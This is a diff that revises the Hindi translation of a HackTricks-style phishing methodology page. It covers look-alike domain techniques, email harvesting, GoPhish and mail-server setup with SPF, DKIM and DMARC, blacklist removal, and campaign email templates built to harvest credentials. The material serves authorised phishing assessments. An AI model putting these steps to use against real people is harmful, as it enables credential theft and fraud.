@@ -1,76 +1,76 @@
-# Phishing Methodology
+# <span class="translation-source-anchor" id="phishing-methodology"></span>फ़िशिंग कार्यप्रणाली
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## Methodology
+## <span class="translation-source-anchor" id="methodology"></span>कार्यप्रणाली
 
-1. Victim की reconnaissance करें
-   1. **victim domain** चुनें।
-   2. कुछ बुनियादी web enumeration करके **victim द्वारा इस्तेमाल किए जाने वाले login portals खोजें** और **तय करें** कि आप किसकी **नकल करेंगे**।
-   3. ईमेल **खोजने** के लिए **OSINT** का इस्तेमाल करें।
-2. Environment तैयार करें
-   1. Phishing assessment के लिए इस्तेमाल किया जाने वाला **domain खरीदें**।
-   2. ईमेल सेवा से जुड़े records (SPF, DMARC, DKIM, rDNS) **configure करें**।
-   3. VPS पर **gophish** configure करें।
-3. Campaign तैयार करें
-   1. **ईमेल template** तैयार करें।
-   2. Credentials चुराने के लिए **web page** तैयार करें।
-4. Campaign लॉन्च करें!
+1. पीड़ित की टोह लें
+   1. **पीड़ित का डोमेन** चुनें।
+   2. कुछ बुनियादी वेब जाँच करें, **पीड़ित द्वारा इस्तेमाल किए जाने वाले लॉगिन पोर्टल खोजें** और **तय करें** कि आप किसका **प्रतिरूपण** करेंगे।
+   3. **OSINT** का इस्तेमाल करके **ईमेल पते खोजें**।
+2. वातावरण तैयार करें
+   1. फ़िशिंग आकलन के लिए इस्तेमाल करने वाला **डोमेन खरीदें**
+   2. ईमेल सेवा से जुड़े रिकॉर्ड (SPF, DMARC, DKIM, rDNS) **कॉन्फ़िगर करें**
+   3. VPS पर **gophish** कॉन्फ़िगर करें
+3. अभियान तैयार करें
+   1. **ईमेल टेम्पलेट** तैयार करें
+   2. क्रेडेंशियल चुराने के लिए **वेब पेज** तैयार करें
+4. अभियान शुरू करें!
 
-## मिलते-जुलते domain names बनाएं या भरोसेमंद domain खरीदें
+## <span class="translation-source-anchor" id="generate-similar-domain-names-or-buy-a-trusted-domain"></span>मिलते-जुलते डोमेन नाम बनाएँ या कोई भरोसेमंद डोमेन खरीदें
 
-### Domain Name Variation Techniques
+### <span class="translation-source-anchor" id="domain-name-variation-techniques"></span>डोमेन नाम में बदलाव की तकनीकें
 
-- **Keyword**: Domain name में मूल domain का कोई महत्वपूर्ण **keyword शामिल होता है** (उदाहरण के लिए, zelster.com-management.com)।<sup>[[1]](#references)</sup>
-- **hypened subdomain**: Subdomain के **dot को hyphen से बदलें** (उदाहरण के लिए, www-zelster.com)।
-- **New TLD**: नए **TLD** का इस्तेमाल करने वाला वही domain (उदाहरण के लिए, zelster.org)।
-- **Homoglyph**: Domain name के किसी अक्षर को **उससे मिलता-जुलता दिखने वाला अक्षर** बनाकर **बदलता है** (उदाहरण के लिए, zelfser.com)।
+- **कीवर्ड**: डोमेन नाम में मूल डोमेन का कोई महत्वपूर्ण **कीवर्ड** **शामिल होता है** (उदाहरण: zelster.com-management.com)।<sup>[[1]](#references)</sup>
+- **हाइफ़न वाला सबडोमेन**: सबडोमेन में **डॉट की जगह हाइफ़न** लगाएँ (उदाहरण: www-zelster.com)।
+- **नया TLD**: **नए TLD** वाला वही डोमेन (उदाहरण: zelster.org)
+- **होमोग्लिफ़**: डोमेन नाम के किसी अक्षर को **दिखने में मिलते-जुलते अक्षरों** से **बदलें** (उदाहरण: zelfser.com)।
 
 
 {{#ref}}
 homograph-attacks.md
 {{#endref}}
-- **Transposition:** Domain name के **दो अक्षरों की जगह बदलता है** (उदाहरण के लिए, zelsetr.com)।
-- **Singularization/Pluralization**: Domain name के अंत में “s” जोड़ता या हटाता है (उदाहरण के लिए, zeltsers.com)।
-- **Omission**: Domain name से एक अक्षर **हटाता है** (उदाहरण के लिए, zelser.com)।
-- **Repetition:** Domain name में एक अक्षर **दोहराता है** (उदाहरण के लिए, zeltsser.com)।
-- **Replacement**: Homoglyph जैसा, लेकिन कम stealthy। Domain name के किसी अक्षर को बदलता है, संभवतः ऐसे अक्षर से जो keyboard पर मूल अक्षर के पास हो (उदाहरण के लिए, zektser.com)।
-- **Subdomained**: Domain name के अंदर एक **dot** जोड़ता है (उदाहरण के लिए, ze.lster.com)।
-- **Insertion**: Domain name में एक अक्षर **जोड़ता है** (उदाहरण के लिए, zerltser.com)।
-- **Missing dot**: TLD को domain name के अंत में जोड़ता है (उदाहरण के लिए, zelstercom.com)।
+- **अक्षर उलट-पुलट:** डोमेन नाम में **दो अक्षरों की जगह बदलें** (उदाहरण: zelsetr.com)।
+- **एकवचन/बहुवचन बनाना**: डोमेन नाम के अंत में “s” जोड़ें या हटाएँ (उदाहरण: zeltsers.com)।
+- **अक्षर हटाना**: डोमेन नाम से एक अक्षर **हटाएँ** (उदाहरण: zelser.com)।
+- **अक्षर दोहराना:** डोमेन नाम के किसी एक अक्षर को **दोहराएँ** (उदाहरण: zeltsser.com)।
+- **प्रतिस्थापन**: होमोग्लिफ़ जैसा, लेकिन कम छिपा हुआ। यह डोमेन नाम के किसी एक अक्षर को बदल देता है, संभवतः कीबोर्ड पर मूल अक्षर के पास वाले अक्षर से (उदा., zektser.com)।
+- **सबडोमेन बनाना**: डोमेन नाम के अंदर एक **बिंदु** जोड़ें (उदा., ze.lster.com)।
+- **अक्षर जोड़ना**: यह डोमेन नाम में **एक अक्षर जोड़ता है** (उदा., zerltser.com)।
+- **बिंदु छूटना**: TLD को डोमेन नाम के अंत में जोड़ें। (उदा., zelstercom.com)
 
-**Automatic Tools**
+**स्वचालित टूल**
 
 - [**dnstwist**](https://github.com/elceef/dnstwist)
 - [**urlcrazy**](https://github.com/urbanadventurer/urlcrazy)
 
-**Websites**
+**वेबसाइटें**
 
 - [https://dnstwist.it/](https://dnstwist.it)
 - [https://dnstwister.report/](https://dnstwister.report)
 - [https://www.internetmarketingninjas.com/tools/free-tools/domain-typo-generator/](https://www.internetmarketingninjas.com/tools/free-tools/domain-typo-generator/)
 
-### Bitflipping
+### <span class="translation-source-anchor" id="bitflipping"></span>बिट फ़्लिपिंग
 
-इस बात की **संभावना होती है कि संग्रहित या संचार में मौजूद कुछ bits विभिन्न कारणों**, जैसे solar flares, cosmic rays या hardware errors, से अपने-आप flip हो जाएं।
+इस बात की **संभावना होती है कि संग्रहित या संचारित किए जा रहे कुछ बिट विभिन्न कारकों, जैसे सौर ज्वालाओं, कॉस्मिक किरणों या हार्डवेयर की त्रुटियों के कारण अपने आप पलट जाएँ**।
 
-जब इस अवधारणा को **DNS requests पर लागू किया जाता है**, तो संभव है कि **DNS server को मिला domain**, अनुरोध किए गए मूल domain से अलग हो।
+जब इस अवधारणा को **DNS अनुरोधों पर लागू किया जाता है**, तो संभव है कि **DNS सर्वर को प्राप्त डोमेन** उस डोमेन से अलग हो, जिसका मूल रूप से अनुरोध किया गया था।
 
-उदाहरण के लिए, "windows.com" में एक bit बदलने से यह "windnws.com" बन सकता है।
+उदाहरण के लिए, "windows.com" डोमेन में एक बिट बदलने से यह "windnws.com" बन सकता है।
 
-Attackers **इसका फायदा उठाने के लिए victim के domain से मिलते-जुलते कई bit-flipping domains register कर सकते हैं**। उनका मकसद वैध users को अपने infrastructure पर redirect करना होता है।
+हमलावर **पीड़ित के डोमेन से मिलते-जुलते कई बिट-फ़्लिपिंग डोमेन पंजीकृत करके इसका फ़ायदा उठा सकते हैं**। उनका इरादा वैध उपयोगकर्ताओं को अपने बुनियादी ढाँचे पर रीडायरेक्ट करना होता है।
 
-अधिक जानकारी के लिए [https://www.bleepingcomputer.com/news/security/hijacking-traffic-to-microsoft-s-windowscom-with-bitflipping/](https://www.bleepingcomputer.com/news/security/hijacking-traffic-to-microsoft-s-windowscom-with-bitflipping/) पढ़ें।<sup>[[10]](#references)[[11]](#references)</sup>
+अधिक जानकारी के लिए पढ़ें [https://www.bleepingcomputer.com/news/security/hijacking-traffic-to-microsoft-s-windowscom-with-bitflipping/](https://www.bleepingcomputer.com/news/security/hijacking-traffic-to-microsoft-s-windowscom-with-bitflipping/)।<sup>[[10]](#references)[[11]](#references)</sup>
 
-### भरोसेमंद domain खरीदें
+### <span class="translation-source-anchor" id="buy-a-trusted-domain"></span>विश्वसनीय डोमेन खरीदें
 
-इस्तेमाल के लिए एक expired domain खोजने हेतु [https://www.expireddomains.net/](https://www.expireddomains.net) पर खोज सकते हैं।\
-यह सुनिश्चित करने के लिए कि आप जो expired domain खरीदने वाले हैं, उसका **SEO पहले से अच्छा है**, आप देख सकते हैं कि उसे यहां किस श्रेणी में रखा गया है:
+आप [https://www.expireddomains.net/](https://www.expireddomains.net) पर कोई ऐसा समाप्त हो चुका डोमेन खोज सकते हैं जिसका आप उपयोग कर सकें।\
+यह सुनिश्चित करने के लिए कि आप जो समाप्त हो चुका डोमेन खरीदने वाले हैं, उसका **SEO पहले से अच्छा है** , आप देख सकते हैं कि उसे कहाँ वर्गीकृत किया गया है:
 
 - [http://www.fortiguard.com/webfilter](http://www.fortiguard.com/webfilter)
 - [https://urlfiltering.paloaltonetworks.com/query/](https://urlfiltering.paloaltonetworks.com/query/)
 
-## ईमेल खोजना
+## <span class="translation-source-anchor" id="discovering-emails"></span>ईमेल खोजें
 
 - [https://github.com/laramies/theHarvester](https://github.com/laramies/theHarvester) (100% मुफ़्त)
 - [https://phonebook.cz/](https://phonebook.cz) (100% मुफ़्त)
@@ -78,27 +78,27 @@ Attackers **इसका फायदा उठाने के लिए victim
 - [https://hunter.io/](https://hunter.io)
 - [https://anymailfinder.com/](https://anymailfinder.com)
 
-और अधिक valid email addresses **खोजने** या पहले से खोजे गए addresses को **verify करने** के लिए जांचें कि क्या आप victim के SMTP servers पर brute-force कर सकते हैं। [यहां जानें कि email address को verify/discover कैसे करें](../../network-services-pentesting/pentesting-smtp/index.html#username-bruteforce-enumeration)।\
-इसके अलावा, यह न भूलें कि अगर users अपने mail तक पहुंचने के लिए **किसी web portal का इस्तेमाल करते हैं**, तो आप जांच सकते हैं कि क्या वह **username brute force** के लिए vulnerable है, और संभव हो तो vulnerability का फायदा उठा सकते हैं।
+अधिक वैध ईमेल पते **खोजने** या पहले से खोजे गए पतों को **सत्यापित करने** के लिए, आप यह जाँच सकते हैं कि पीड़ित के SMTP सर्वरों पर उन्हें ब्रूट-फ़ोर्स करके खोजा जा सकता है या नहीं। [ईमेल पता सत्यापित/खोजना सीखें](../../network-services-pentesting/pentesting-smtp/index.html#username-bruteforce-enumeration)।\
+इसके अलावा, यह न भूलें कि यदि उपयोगकर्ता अपने ईमेल तक पहुँचने के लिए **किसी वेब पोर्टल का उपयोग करते हैं**, तो आप जाँच सकते हैं कि वह **उपयोगकर्ता नाम पर ब्रूट फ़ोर्स हमले** के प्रति असुरक्षित है या नहीं, और संभव होने पर उस भेद्यता का फ़ायदा उठा सकते हैं।
 
-## GoPhish configure करना
+## <span class="translation-source-anchor" id="configuring-gophish"></span>GoPhish कॉन्फ़िगर करना
 
-### Installation
+### <span class="translation-source-anchor" id="installation"></span>इंस्टॉलेशन
 
-इसे [https://github.com/gophish/gophish/releases/tag/v0.11.0](https://github.com/gophish/gophish/releases/tag/v0.11.0) से download कर सकते हैं।
+इसे [https://github.com/gophish/gophish/releases/tag/v0.11.0](https://github.com/gophish/gophish/releases/tag/v0.11.0) से डाउनलोड कर सकते हैं
 
-इसे download करके `/opt/gophish` के अंदर decompress करें और `/opt/gophish/gophish` चलाएं।\
-Output में port 3333 पर admin user के लिए password दिया जाएगा। इसलिए, उस port पर जाएं और admin password बदलने के लिए उन credentials का इस्तेमाल करें। आपको उस port को local पर tunnel करना पड़ सकता है:
+इसे डाउनलोड करके `/opt/gophish` के अंदर अनज़िप करें और `/opt/gophish/gophish`\
+ चलाएँ। आउटपुट में पोर्ट 3333 पर एडमिन उपयोगकर्ता के लिए एक पासवर्ड दिया जाएगा। इसलिए, उस पोर्ट तक पहुँचें और एडमिन पासवर्ड बदलने के लिए उन क्रेडेंशियल का उपयोग करें। आपको उस पोर्ट को लोकल मशीन पर टनल करना पड़ सकता है:
 
 ```bash
 ssh -L 3333:127.0.0.1:3333 <user>@<ip>
 ```
 
-### कॉन्फ़िगरेशन
+### <span class="translation-source-anchor" id="configuration"></span>कॉन्फ़िगरेशन
 
-**TLS certificate कॉन्फ़िगरेशन**
+**TLS प्रमाणपत्र कॉन्फ़िगरेशन**
 
-इस चरण से पहले, जिस domain का आप उपयोग करने वाले हैं, उसे **खरीद चुके** होने चाहिए और वह उस **VPS के IP** पर **point** होना चाहिए जहाँ आप **gophish** कॉन्फ़िगर कर रहे हैं।
+इस चरण से पहले, आपको वह **डोमेन पहले ही खरीद लेना चाहिए** जिसका आप उपयोग करने जा रहे हैं, और उसे उस VPS के **IP पते** पर **पॉइंट** करना चाहिए जहाँ आप **gophish** कॉन्फ़िगर कर रहे हैं।
 
 ```bash
 DOMAIN="<domain>"
@@ -116,26 +116,26 @@ cp "/etc/letsencrypt/live/$DOMAIN/privkey.pem" /opt/gophish/ssl_keys/key.pem
 cp "/etc/letsencrypt/live/$DOMAIN/fullchain.pem" /opt/gophish/ssl_keys/key.crt​
 ```
 
-**Mail configuration**
+**मेल कॉन्फ़िगरेशन**
 
 इंस्टॉल करना शुरू करें: `apt-get install postfix`
 
-फिर निम्न फ़ाइलों में domain जोड़ें:
+फिर इन फ़ाइलों में डोमेन जोड़ें:
 
-- **/etc/postfix/virtual_domains**
-- **/etc/postfix/transport**
-- **/etc/postfix/virtual_regexp**
+- `/etc/postfix/virtual_domains`
+- `/etc/postfix/transport`
+- `/etc/postfix/virtual_regexp`
 
-**/etc/postfix/main.cf** के अंदर निम्न variables की values भी बदलें
+इसके बाद `/etc/postfix/main.cf` में इन वेरिएबल को भी बदलें:
 
 `myhostname = <domain>`\
 `mydestination = $myhostname, <domain>, localhost.com, localhost`
 
-अंत में **`/etc/hostname`** और **`/etc/mailname`** फ़ाइलों को अपने domain name से बदलें और **अपने VPS को restart करें।**
+अंत में, **`/etc/hostname`** और **`/etc/mailname`** फ़ाइलों में अपने डोमेन का नाम डालें और **अपने VPS को रीस्टार्ट करें।**
 
-अब, `mail.<domain>` का एक **DNS A record** बनाएँ, जो VPS के **IP address** की ओर point करे, और `mail.<domain>` की ओर point करने वाला एक **DNS MX** record बनाएँ।
+अब `mail.<domain>` का एक **DNS A रिकॉर्ड** बनाएँ, जो VPS के **IP पते** पर पॉइंट करे, और **DNS MX** रिकॉर्ड बनाएँ, जो `mail.<domain>` पर पॉइंट करे।
 
-अब email भेजने का परीक्षण करते हैं:
+अब ईमेल भेजकर परीक्षण करते हैं:
 
 ```bash
 apt install mailutils
@@ -144,8 +144,8 @@ echo "This is the body of the email" | mail -s "This is the subject line" test@e
 
 **Gophish कॉन्फ़िगरेशन**
 
-gophish को चलाना बंद करें और इसे कॉन्फ़िगर करें।\
-`/opt/gophish/config.json` को निम्नानुसार संशोधित करें (https के उपयोग पर ध्यान दें):
+gophish को बंद करें और इसे कॉन्फ़िगर करें।\
+ `/opt/gophish/config.json` को नीचे दिए अनुसार बदलें (https के उपयोग पर ध्यान दें):
 
 ```bash
 {
@@ -172,9 +172,9 @@ gophish को चलाना बंद करें और इसे कॉन
 }
 ```
 
-**gophish service कॉन्फ़िगर करें**
+**gophish सेवा कॉन्फ़िगर करें**
 
-gophish service बनाने के लिए, ताकि यह अपने-आप शुरू हो सके और service के रूप में प्रबंधित किया जा सके, आप निम्नलिखित सामग्री वाली फ़ाइल `/etc/init.d/gophish` बना सकते हैं:
+gophish सेवा बनाने के लिए, ताकि इसे अपने-आप शुरू किया जा सके और एक सेवा के रूप में प्रबंधित किया जा सके, आप `/etc/init.d/gophish` फ़ाइल में नीचे दी गई सामग्री जोड़ सकते हैं:
 
 ```bash
 #!/bin/bash
@@ -223,7 +223,7 @@ case $1 in
 esac
 ```
 
-सेवा को कॉन्फ़िगर करना और उसकी जाँच करना पूरा करें:
+सेवा का कॉन्फ़िगरेशन पूरा करें और इसकी जाँच इस तरह करें:
 
 ```bash
 mkdir /var/log/gophish
@@ -236,66 +236,66 @@ ss -l | grep "3333\|443"
 service gophish stop
 ```
 
-## Mail server और domain कॉन्फ़िगर करना
+## <span class="translation-source-anchor" id="configuring-mail-server-and-domain"></span>मेल सर्वर और डोमेन कॉन्फ़िगर करना
 
-### इंतज़ार करें और वैध दिखें
+### <span class="translation-source-anchor" id="wait--be-legit"></span>इंतज़ार करें और वैध बने रहें
 
-Domain जितना पुराना होगा, spam के रूप में पकड़े जाने की संभावना उतनी ही कम होगी। इसलिए phishing assessment से पहले जितना संभव हो उतना इंतज़ार करें (कम से कम 1 सप्ताह)। इसके अलावा, अगर आप किसी प्रतिष्ठित क्षेत्र के बारे में एक page डालते हैं, तो उससे मिलने वाली reputation बेहतर होगी।
+डोमेन जितना पुराना होगा, उसके स्पैम के रूप में पकड़े जाने की संभावना उतनी ही कम होगी। इसलिए फ़िशिंग आकलन से पहले जितना संभव हो उतना इंतज़ार करें (कम से कम 1 सप्ताह)। इसके अलावा, अगर आप प्रतिष्ठित क्षेत्र से जुड़ा कोई पेज डालते हैं, तो प्राप्त प्रतिष्ठा बेहतर होगी।
 
 ध्यान दें कि भले ही आपको एक सप्ताह इंतज़ार करना पड़े, आप अभी सब कुछ कॉन्फ़िगर करना पूरा कर सकते हैं।
 
-### Reverse DNS (rDNS) record कॉन्फ़िगर करें
+### <span class="translation-source-anchor" id="configure-reverse-dns-rdns-record"></span>रिवर्स DNS (rDNS) रिकॉर्ड कॉन्फ़िगर करें
 
-एक rDNS (PTR) record सेट करें, जो VPS के IP address को domain name पर resolve करे।
+ऐसा rDNS (PTR) रिकॉर्ड सेट करें जो VPS के IP पते को डोमेन नाम पर रिज़ॉल्व करे।
 
-### Sender Policy Framework (SPF) Record
+### <span class="translation-source-anchor" id="sender-policy-framework-spf-record"></span>Sender Policy Framework (SPF) रिकॉर्ड
 
-आपको **नए domain के लिए SPF record कॉन्फ़िगर करना होगा**। अगर आपको नहीं पता कि SPF record क्या होता है, तो [**यह page पढ़ें**](../../network-services-pentesting/pentesting-smtp/index.html#spf)।
+आपको **नए डोमेन के लिए SPF रिकॉर्ड कॉन्फ़िगर करना होगा**। अगर आपको नहीं पता कि SPF रिकॉर्ड क्या होता है, तो [**यह पेज पढ़ें**](../../network-services-pentesting/pentesting-smtp/index.html#spf)।
 
-अपनी SPF policy बनाने के लिए [https://www.spfwizard.net/](https://www.spfwizard.net) का इस्तेमाल कर सकते हैं (VPS machine का IP इस्तेमाल करें)
+आप अपनी SPF नीति बनाने के लिए [https://www.spfwizard.net/](https://www.spfwizard.net) का उपयोग कर सकते हैं (VPS मशीन का IP इस्तेमाल करें)।
 
-![phishing domain के लिए SPF record बनाने वाला SPF Wizard form](<../../images/image (1037).png>)
+![फ़िशिंग डोमेन के लिए SPF रिकॉर्ड बनाने हेतु SPF विज़ार्ड फ़ॉर्म](<../../images/image (1037).png>)
 
-यह वह content है जिसे domain के अंदर TXT record में सेट करना होगा:
+यह वह सामग्री है जिसे डोमेन के TXT रिकॉर्ड में सेट करना होगा:
 
 ```bash
 v=spf1 mx a ip4:ip.ip.ip.ip ?all
 ```
 
-### Domain-based Message Authentication, Reporting & Conformance (DMARC) रिकॉर्ड
+### <span class="translation-source-anchor" id="domain-based-message-authentication-reporting--conformance-dmarc-record"></span>डोमेन-आधारित संदेश प्रमाणीकरण, रिपोर्टिंग और अनुरूपता (DMARC) रिकॉर्ड
 
-आपको **नए domain के लिए DMARC रिकॉर्ड कॉन्फ़िगर करना होगा**। अगर आपको नहीं पता कि DMARC रिकॉर्ड क्या होता है, तो [**यह पेज पढ़ें**](../../network-services-pentesting/pentesting-smtp/index.html#dmarc).
+आपको **नए डोमेन के लिए DMARC रिकॉर्ड कॉन्फ़िगर करना होगा**। अगर आपको नहीं पता कि DMARC रिकॉर्ड क्या होता है, तो [**यह पेज पढ़ें**](../../network-services-pentesting/pentesting-smtp/index.html#dmarc)।
 
-आपको `_dmarc.<domain>` hostname की ओर इंगित करने वाला एक नया DNS TXT रिकॉर्ड बनाना होगा, जिसमें निम्नलिखित content हो:
+आपको निम्नलिखित सामग्री के साथ होस्टनेम `_dmarc.<domain>` की ओर संकेत करने वाला एक नया DNS TXT रिकॉर्ड बनाना होगा:
 
 ```bash
 v=DMARC1; p=none
 ```
 
-### DomainKeys Identified Mail (DKIM)
+### <span class="translation-source-anchor" id="domainkeys-identified-mail-dkim"></span>डोमेनकीज़ आइडेंटिफ़ाइड मेल (DKIM)
 
-आपको **नए domain के लिए DKIM configure करना होगा**। अगर आपको नहीं पता कि DKIM record क्या होता है, तो [**यह पेज पढ़ें**](../../network-services-pentesting/pentesting-smtp/index.html#dkim)।
+आपको **नए डोमेन के लिए DKIM कॉन्फ़िगर करना होगा**। अगर आपको नहीं पता कि DKIM रिकॉर्ड क्या होता है, तो [**यह पेज पढ़ें**](../../network-services-pentesting/pentesting-smtp/index.html#dkim)।
 
-यह tutorial इस पर आधारित है: [https://www.digitalocean.com/community/tutorials/how-to-install-and-configure-dkim-with-postfix-on-debian-wheezy](https://www.digitalocean.com/community/tutorials/how-to-install-and-configure-dkim-with-postfix-on-debian-wheezy).<sup>[[5]](#references)</sup>
+यह ट्यूटोरियल इस पर आधारित है: [https://www.digitalocean.com/community/tutorials/how-to-install-and-configure-dkim-with-postfix-on-debian-wheezy](https://www.digitalocean.com/community/tutorials/how-to-install-and-configure-dkim-with-postfix-on-debian-wheezy)।<sup>[[5]](#references)</sup>
 
 > [!TIP]
-> आपको DKIM key द्वारा generate की गई दोनों B64 values को concatenate करना होगा:
+> आपको DKIM कुंजी से बनने वाले दोनों B64 मानों को जोड़ना होगा:
 >
 > ```
 > v=DKIM1; h=sha256; k=rsa; p=MIIBIjANBgkqhkiG9w0BAQEFAAOCAQ8AMIIBCgKCAQEA0wPibdqPtzYk81njjQCrChIcHzxOp8a1wjbsoNtka2X9QXCZs+iXkvw++QsWDtdYu3q0Ofnr0Yd/TmG/Y2bBGoEgeE+YTUG2aEgw8Xx42NLJq2D1pB2lRQPW4IxefROnXu5HfKSm7dyzML1gZ1U0pR5X4IZCH0wOPhIq326QjxJZm79E1nTh3xj" "Y9N/Dt3+fVnIbMupzXE216TdFuifKM6Tl6O/axNsbswMS1TH812euno8xRpsdXJzFlB9q3VbMkVWig4P538mHolGzudEBg563vv66U8D7uuzGYxYT4WS8NVm3QBMg0QKPWZaKp+bADLkOSB9J2nUpk4Aj9KB5swIDAQAB
 > ```
 
-### अपने ईमेल कॉन्फ़िगरेशन स्कोर की जाँच करें
+### <span class="translation-source-anchor" id="test-your-email-configuration-score"></span>अपने ईमेल कॉन्फ़िगरेशन का स्कोर जाँचें
 
-आप यह [https://www.mail-tester.com/](https://www.mail-tester.com) का उपयोग करके कर सकते हैं\
-बस पेज खोलें और उनके दिए गए पते पर ईमेल भेजें:
+आप यह काम [https://www.mail-tester.com/](https://www.mail-tester.com) का उपयोग करके कर सकते हैं।\
+बस पेज खोलें और उनके दिए गए पते पर एक ईमेल भेजें:
 
 ```bash
 echo "This is the body of the email" | mail -s "This is the subject line" test-iimosa79z@srv1.mail-tester.com
 ```
 
-आप `check-auth@verifier.port25.com` पर ईमेल भेजकर और **जवाब पढ़कर** अपनी **ईमेल कॉन्फ़िगरेशन भी जाँच सकते हैं** (इसके लिए आपको port **25** खोलना होगा और अगर आप root के रूप में ईमेल भेजते हैं, तो जवाब `/var/mail/root` फ़ाइल में देखना होगा)।\
-जाँचें कि आप सभी टेस्ट पास करते हैं:
+आप `check-auth@verifier.port25.com` पर ईमेल भेजकर और **जवाब पढ़कर** भी **अपने ईमेल कॉन्फ़िगरेशन की जाँच** कर सकते हैं (इसके लिए आपको पोर्ट **25** **खोलना** होगा और फ़ाइल _/var/mail/root_ में जवाब देखना होगा अगर आप ईमेल root के रूप में भेजते हैं)।\
+जाँचें कि आपने सभी परीक्षण पास कर लिए हैं:
 
 ```bash
 ==========================================================
@@ -308,7 +308,7 @@ Sender-ID check:    pass
 SpamAssassin check: ham
 ```
 
-आप **अपने नियंत्रण वाले Gmail खाते पर संदेश** भी भेज सकते हैं, और अपने Gmail inbox में **ईमेल के headers** जाँच सकते हैं। `Authentication-Results` header field में `dkim=pass` मौजूद होना चाहिए।
+आप **अपने नियंत्रण वाले Gmail खाते पर संदेश** भी भेज सकते हैं और अपने Gmail इनबॉक्स में **ईमेल के हेडर** जाँच सकते हैं। `dkim=pass` `Authentication-Results` हेडर फ़ील्ड में मौजूद होना चाहिए।
 
 ```
 Authentication-Results: mx.google.com;
@@ -316,34 +316,34 @@ Authentication-Results: mx.google.com;
        dkim=pass header.i=@example.com;
 ```
 
-### ​Spamhaus Blacklist से हटाना
+### <span class="translation-source-anchor" id="removing-from-spamhouse-blacklist"></span>स्पैमहाउस ब्लैकलिस्ट से हटाना
 
-[www.mail-tester.com](https://www.mail-tester.com) पेज बता सकता है कि आपका domain Spamhaus द्वारा ब्लॉक किया जा रहा है या नहीं। आप अपने domain/IP को हटाने का अनुरोध यहाँ कर सकते हैं: ​[https://www.spamhaus.org/lookup/](https://www.spamhaus.org/lookup/)
+[www.mail-tester.com](https://www.mail-tester.com) पेज आपको बता सकता है कि आपका डोमेन स्पैमहाउस द्वारा ब्लॉक किया जा रहा है या नहीं। आप अपने डोमेन/IP को हटाने का अनुरोध यहाँ कर सकते हैं: ​[https://www.spamhaus.org/lookup/](https://www.spamhaus.org/lookup/)
 
-### Microsoft Blacklist से हटाना
+### <span class="translation-source-anchor" id="removing-from-microsoft-blacklist"></span>माइक्रोसॉफ़्ट ब्लैकलिस्ट से हटाना
 
-​​आप अपने domain/IP को हटाने का अनुरोध [https://sender.office.com/](https://sender.office.com) पर कर सकते हैं।
+​​आप अपने डोमेन/IP को हटाने का अनुरोध [https://sender.office.com/](https://sender.office.com) पर कर सकते हैं।
 
-## GoPhish Campaign बनाएँ और लॉन्च करें
+## <span class="translation-source-anchor" id="create--launch-gophish-campaign"></span>GoPhish अभियान बनाएँ और शुरू करें
 
-### Sending Profile
+### <span class="translation-source-anchor" id="sending-profile"></span>भेजने की प्रोफ़ाइल
 
-- sender profile की **पहचान के लिए कोई नाम** सेट करें
-- तय करें कि आप किस account से phishing emails भेजेंगे। सुझाव: _noreply, support, servicedesk, salesforce..._
-- आप username और password खाली छोड़ सकते हैं, लेकिन **Ignore Certificate Errors** को चुनना न भूलें
+- भेजने वाले की प्रोफ़ाइल पहचानने के लिए कोई **नाम सेट करें**
+- तय करें कि आप किस खाते से फ़िशिंग ईमेल भेजेंगे। सुझाव: _noreply, support, servicedesk, salesforce..._
+- आप उपयोगकर्ता नाम और पासवर्ड खाली छोड़ सकते हैं, लेकिन "Ignore Certificate Errors" पर निशान लगाना सुनिश्चित करें
 
-![GoPhish Campaign बनाएँ और लॉन्च करें - Sending Profile: आप username और password खाली छोड़ सकते हैं, लेकिन Ignore Certificate Errors को चुनना न भूलें](<../../images/image (253) (1) (2) (1) (1) (2) (2) (3) (3) (5) (3) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (10) (15) (2).png>)
+![GoPhish अभियान बनाएँ और लॉन्च करें - भेजने की प्रोफ़ाइल: आप उपयोगकर्ता नाम और पासवर्ड खाली छोड़ सकते हैं, लेकिन "Ignore Certificate Errors" पर निशान लगाना सुनिश्चित करें](<../../images/image (253) (1) (2) (1) (1) (2) (2) (3) (3) (5) (3) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (10) (15) (2).png>)
 
 > [!TIP]
-> यह जाँचने के लिए कि सब कुछ काम कर रहा है, "**Send Test Email**" सुविधा का इस्तेमाल करने की सलाह दी जाती है।\
-> मेरा सुझाव है कि परीक्षण करते समय blacklist में आने से बचने के लिए **test emails, 10min mail addresses पर भेजें**।
+> यह जाँचने के लिए कि सब कुछ काम कर रहा है, "**परीक्षण ईमेल भेजें**" सुविधा का उपयोग करने की सिफ़ारिश की जाती है।\
+> मेरा सुझाव है कि परीक्षण करते समय ब्लैकलिस्ट होने से बचने के लिए **परीक्षण ईमेल 10min मेल पतों पर भेजें**।
 
-### Email Template
+### <span class="translation-source-anchor" id="email-template"></span>ईमेल टेम्पलेट
 
-- template की **पहचान के लिए कोई नाम** सेट करें
-- फिर एक **subject** लिखें (कुछ असामान्य नहीं, बस ऐसा कुछ जिसकी आप किसी नियमित email में उम्मीद कर सकते हैं)
-- सुनिश्चित करें कि आपने "**Add Tracking Image**" चुना है
-- **email template** लिखें (आप निम्नलिखित उदाहरण की तरह variables का इस्तेमाल कर सकते हैं):
+- टेम्पलेट की **पहचान के लिए कोई नाम** सेट करें
+- फिर एक **विषय** लिखें (कुछ भी अजीब नहीं, बस ऐसा विषय जिसे आप किसी सामान्य ईमेल में पढ़ने की उम्मीद कर सकते हैं)
+- सुनिश्चित करें कि आपने "**ट्रैकिंग इमेज जोड़ें**" पर निशान लगाया है
+- **ईमेल टेम्पलेट** लिखें (आप निम्न उदाहरण की तरह वैरिएबल का उपयोग कर सकते हैं):
 
 ```html
 <html>
@@ -364,62 +364,62 @@ WRITE HERE SOME SIGNATURE OF SOMEONE FROM THE COMPANY
 </html>
 ```
 
-ध्यान दें कि **ईमेल की विश्वसनीयता बढ़ाने के लिए**, क्लाइंट के किसी ईमेल से हस्ताक्षर इस्तेमाल करने की सलाह दी जाती है। सुझाव:
+ध्यान दें कि **ईमेल की विश्वसनीयता बढ़ाने के लिए**, क्लाइंट के किसी ईमेल के हस्ताक्षर का उपयोग करने की सिफ़ारिश की जाती है। सुझाव:
 
